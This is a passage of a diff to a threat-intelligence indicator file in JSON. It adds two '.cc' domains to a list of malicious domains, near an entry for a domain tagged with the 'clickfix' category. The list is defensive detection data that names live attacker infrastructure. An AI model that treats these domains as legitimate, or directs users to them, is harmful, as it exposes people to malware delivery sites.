+  },
+  {
    "indicator": "yihong-medical.com",
    "type": "domain",
    "category": "clickfix",
@@ -333338,7 +333908,9 @@
     "fudcomcheck.art",
     "govrobczxc.cc",
     "fcdnbovres.cc",
-    "ocscdetec22.cc"
+    "ocscdetec22.cc",
+    "ttccssl20co.cc",
+    "ttctsslre20.cc"
    ]
   },
   {
